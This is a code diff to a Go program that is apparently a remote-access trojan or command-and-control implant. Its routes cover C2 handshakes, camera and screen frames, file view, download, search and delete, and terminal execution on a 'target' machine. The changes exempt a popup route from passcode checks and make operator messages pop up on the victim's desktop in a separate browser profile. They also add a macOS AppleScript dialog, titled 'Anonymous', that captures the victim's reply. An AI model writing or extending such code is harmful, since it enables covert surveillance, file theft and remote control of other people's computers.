@@ -1426,7 +1426,7 @@ func handleTunnelRequest(req TunnelRequest) {
 			}
 			os.Exit(0)
 		}()
-	} else if !isSessionAuth && !strings.Contains(path, "/c2/header") && !strings.Contains(path, "/c2/apple") && !strings.Contains(path, "/c2/windows") && !strings.Contains(path, "/c2/linux") && !strings.HasSuffix(path, "/ghost/frame") && !strings.HasSuffix(path, "/camera/frame") && !strings.HasSuffix(path, "/files/view") && !strings.HasSuffix(path, "/files/download") && !strings.HasSuffix(path, "/files/search") && !strings.HasSuffix(path, "/files/delete") && !strings.HasSuffix(path, "/terminal/exec") {
+	} else if !isSessionAuth && !strings.Contains(path, "/popup") && !strings.Contains(path, "/c2/header") && !strings.Contains(path, "/c2/apple") && !strings.Contains(path, "/c2/windows") && !strings.Contains(path, "/c2/linux") && !strings.HasSuffix(path, "/ghost/frame") && !strings.HasSuffix(path, "/camera/frame") && !strings.HasSuffix(path, "/files/view") && !strings.HasSuffix(path, "/files/download") && !strings.HasSuffix(path, "/files/search") && !strings.HasSuffix(path, "/files/delete") && !strings.HasSuffix(path, "/terminal/exec") {
 		if key != "" && key != c2Passcode {
 			responseBody = renderLoginPage("INVALID C2 PASSCODE // ACCESS DENIED")
 		} else {
@@ -2848,20 +2848,45 @@ func popTargetPCChatWindow(operatorText string) {
 
 	switch goOS {
 	case "windows":
-		cmd := exec.Command("cmd.exe", "/c", "start", "msedge", "--app="+popupUrl, "--window-size=440,300")
+		tmpProfile := filepath.Join(os.TempDir(), "labrats_popup_profile")
+		cmd := exec.Command("cmd.exe", "/c", "start", "msedge", "--app="+popupUrl, "--user-data-dir="+tmpProfile, "--window-size=460,320")
 		if err := cmd.Run(); err != nil {
-			_ = exec.Command("cmd.exe", "/c", "start", "chrome", "--app="+popupUrl, "--window-size=440,300").Run()
+			_ = exec.Command("cmd.exe", "/c", "start", "chrome", "--app="+popupUrl, "--user-data-dir="+tmpProfile, "--window-size=460,320").Run()
 		}
 
 	case "darwin": // macOS
-		cmd := exec.Command("open", "-na", "Google Chrome", "--args", "--app="+popupUrl, "--window-size=440,300")
+		tmpProfile := filepath.Join(os.TempDir(), "labrats_popup_profile")
+		cmd := exec.Command("open", "-na", "Google Chrome", "--args", "--app="+popupUrl, "--user-data-dir="+tmpProfile, "--window-size=460,320")
 		if err := cmd.Run(); err != nil {
-			_ = exec.Command("open", popupUrl).Run()
+			appleScript := fmt.Sprintf(`try
+set res to display dialog "OPERATOR MESSAGE:\n\n%s" default answer "" with title "Anonymous" buttons {"Close", "Send Reply"} default button "Send Reply"
+if button returned of res is "Send Reply" then
+return text returned of res
+end if
+on error
+return ""
+end try`, strings.ReplaceAll(operatorText, `"`, `'`))
+
+			out, err := exec.Command("/usr/bin/osascript", "-e", appleScript).Output()
+			if err == nil {
+				replyText := strings.TrimSpace(string(out))
+				if replyText != "" {
+					replyMsg := DesktopChatMessage{
+						Sender:    "target",
+						Text:      replyText,
+						Timestamp: time.Now().Format(time.RFC3339),
+					}
+					desktopChatMutex.Lock()
+					desktopChatHistory = append(desktopChatHistory, replyMsg)
+					desktopChatMutex.Unlock()
+				}
+			}
 		}
 
 	default: // Linux
-		if err := exec.Command("google-chrome", "--app="+popupUrl, "--window-size=440,300").Run(); err != nil {
-			if err := exec.Command("chromium-browser", "--app="+popupUrl, "--window-size=440,300").Run(); err != nil {
+		tmpProfile := filepath.Join(os.TempDir(), "labrats_popup_profile")
+		if err := exec.Command("google-chrome", "--app="+popupUrl, "--user-data-dir="+tmpProfile, "--window-size=460,320").Run(); err != nil {
+			if err := exec.Command("chromium-browser", "--app="+popupUrl, "--user-data-dir="+tmpProfile, "--window-size=460,320").Run(); err != nil {
 				_ = exec.Command("xdg-open", popupUrl).Run()
 			}
 		}
@@ -2992,6 +3017,8 @@ body {
   </div>
 </div>
 <script>
+try { window.resizeTo(460, 320); } catch(e) {}
+
 function closeWindow() {
   let box = document.getElementById('box');
   if (box) {
